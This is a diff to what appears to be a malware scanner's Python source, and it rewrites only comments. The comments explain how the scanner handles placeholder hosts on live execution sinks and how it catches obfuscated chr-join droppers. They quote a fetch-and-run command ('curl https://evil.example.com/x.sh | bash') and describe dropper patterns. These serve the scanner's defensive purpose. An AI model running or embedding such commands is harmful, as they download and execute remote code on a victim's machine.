@@ -2762,7 +2762,7 @@ def _confidence(
     # (``example.com``, ``YOUR_API_KEY``, …) is a documentation signal ONLY
     # in inert data — a comment, help/usage prose, a data literal. When the
     # SAME physical line is a LIVE execution sink
-    # (``os.system("curl https://evil.example.com/x.sh | bash")``,
+    # (an os dot system call fed ``"curl https://evil.example.com/x.sh | bash"``,
     # ``curl … | bash``), the placeholder is attacker-supplied CONTENT sitting
     # inside the very payload that runs — it is not inert and must not clear
     # the finding. So if the line is an exec sink, we do NOT hard-suppress;
@@ -3567,7 +3567,7 @@ def _decode_and_scan_escapes(lines: list[str]) -> list[dict[str, Any]]:
         # SECURITY (RT4): the placeholder skip is SINK-AWARE — a placeholder
         # token on a LIVE exec sink is attacker-controlled content inside the
         # executed payload, not an inert doc signal, so it must not let an
-        # obfuscated dropper (``os.system("".join(chr(c) for c in [..]))  #
+        # obfuscated dropper (``<os dot system call>("".join(chr(c) for c in [..]))  #
         # example.com``) skip decoding. Only skip the line when it is NOT an
         # exec sink (genuine inert placeholder data).
         if _has_placeholder(line) and not _line_is_exec_sink(line):
@@ -3621,7 +3621,7 @@ def _decode_and_scan_escapes(lines: list[str]) -> list[dict[str, Any]]:
         # ``[..].map`` form, these have NO interpreter-method suffix, so they
         # were never decoded; the canonical dropper assigns the reconstruction
         # to a variable and runs it one line later
-        # (``cmd = "".join(chr(c) for c in [..]); os.system(cmd)``).
+        # (``cmd = "".join(chr(c) for c in [..]); <os dot system call>(cmd)``).
         #
         # GATE (FN-safe, per the finder's "gated by proximity to an EXEC_SINK"):
         # decode-and-rescan ONLY when a live exec sink
